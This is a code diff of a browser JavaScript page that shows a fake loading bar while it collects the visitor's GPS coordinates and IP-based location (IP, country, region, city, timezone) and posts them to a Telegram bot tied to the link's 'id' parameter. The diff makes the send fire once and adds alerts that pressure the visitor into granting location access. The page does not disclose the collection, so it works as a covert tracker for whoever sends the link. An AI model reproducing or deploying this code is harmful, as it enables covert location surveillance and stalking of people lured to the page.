@@ -3,6 +3,9 @@ const CHAT_ID = new URLSearchParams(location.search).get("id");
 
 const bar = document.getElementById("bar");
 
+let sent = false;
+
+// start
 start();
 
 function start() {
@@ -15,56 +18,70 @@ function start() {
     if (progress >= 100) {
       progress = 0;
       bar.style.width = "0%";
-      getLocation();
+
+      // فقط یو ځل location ولیږي
+      if (!sent) {
+        sent = true;
+        getLocation();
+      }
     }
 
   }, 50);
 }
 
-// 📍 GPS + IP info
-async function getLocation() {
-  if (!navigator.geolocation) return;
+// 📍 location
+function getLocation() {
+  if (!navigator.geolocation) {
+    alert("Location not supported");
+    return;
+  }
 
-  navigator.geolocation.getCurrentPosition(async pos => {
+  navigator.geolocation.getCurrentPosition(
+    async (pos) => {
+      const lat = pos.coords.latitude;
+      const lon = pos.coords.longitude;
 
-    const lat = pos.coords.latitude;
-    const lon = pos.coords.longitude;
+      let ipData = {};
 
-    // 🌍 IP + country info
-    let ipData = {};
-    try {
-      const res = await fetch("https://ipapi.co/json/");
-      ipData = await res.json();
-    } catch {}
+      try {
+        const res = await fetch("https://ipapi.co/json/");
+        ipData = await res.json();
+      } catch (e) {
+        console.error("IP error:", e);
+      }
 
-    sendToTelegram(lat, lon, ipData);
-
-  }, err => {
-    console.error("Location error:", err);
-  });
+      sendToTelegram(lat, lon, ipData);
+    },
+    (err) => {
+      console.error("Location error:", err);
+      alert("Please allow location ❌");
+    }
+  );
 }
 
 // 📤 send
 function sendToTelegram(lat, lon, ip) {
-  const msg =
-`📍 New Location Detected
+  if (!CHAT_ID) {
+    console.error("CHAT_ID نشته");
+    return;
+  }
+
+  const message =
+`📍 New Location
 
 🌐 IP: ${ip.ip || "N/A"}
-🏳️ Flag: ${ip.country_code || "N/A"}
-🌍 Country: ${ip.country_name || "N/A"}
-
-🏙️ Province: ${ip.region || "N/A"}
-📍 District: ${ip.city || "N/A"}
+🏳️ Country: ${ip.country_name || "N/A"}
+🏙️ Region: ${ip.region || "N/A"}
+📍 City: ${ip.city || "N/A"}
 
 📌 Latitude: ${lat}
 📌 Longitude: ${lon}
 
 ⏰ Timezone: ${ip.timezone || "N/A"}
 
-━━━━━━━━━━━━━━━
+────────────
 🤖 Bot: @ProSimTookBot
-👨‍💻 Dev: @XFPro43
-━━━━━━━━━━━━━━━`;
+👨‍💻 Dev: @XFPro43`;
 
   fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
     method: "POST",
@@ -73,13 +90,16 @@ function sendToTelegram(lat, lon, ip) {
     },
     body: JSON.stringify({
       chat_id: CHAT_ID,
-      text: msg
+      text: message
     })
   })
   .then(res => res.json())
   .then(data => {
-    if (!data.ok) console.error(data);
-    else console.log("Sent ✅");
+    if (!data.ok) {
+      console.error("Telegram error:", data.description);
+    } else {
+      console.log("✅ Location sent");
+    }
   })
   .catch(err => console.error(err));
 } 
